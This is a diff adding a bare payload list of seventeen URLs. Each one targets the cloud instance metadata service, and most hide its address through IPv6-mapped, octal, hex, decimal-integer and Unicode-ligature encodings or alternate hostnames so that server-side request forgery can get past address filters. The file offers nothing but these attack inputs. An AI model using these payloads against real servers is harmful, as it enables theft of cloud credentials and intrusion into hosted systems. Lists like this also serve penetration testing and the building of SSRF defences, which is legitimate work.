@@ -1,0 +1,17 @@
+http://::FFFF:169.254.169.254/latest/meta-data/
+http://[::FFFF:169.254.169.254]/latest/meta-data/
+http://[::ﬀﬀ:A9FE:A9FE]/latest/meta-data/
+http://[::FFFF:A9FE:A9FE]/latest/meta-data/
+http://[0:0:0:0:0:ﬀﬀ:169.254.169.254]/latest/meta-data/
+http://[0:0:0:0:0:FFFF:A9FE:A9FE]/latest/meta-data/
+http://[FD00:EC2::254]/latest/meta-data/
+http://0251.0376.0251.0376/latest/meta-data/
+http://0x1A9FEA9FE/latest/meta-data/
+http://0xA9.0xFE.0xA9.0xFE/latest/meta-data/
+http://0xA9.254.0251.0376/latest/meta-data/
+http://169.16689662/latest/meta-data/
+http://169.254.169.254/latest/meta-data/
+http://169.254.43518/latest/meta-data/
+http://2852039166/latest/meta-data/
+http://45801712126/latest/meta-data/
+http://instance-data/latest/meta-data/
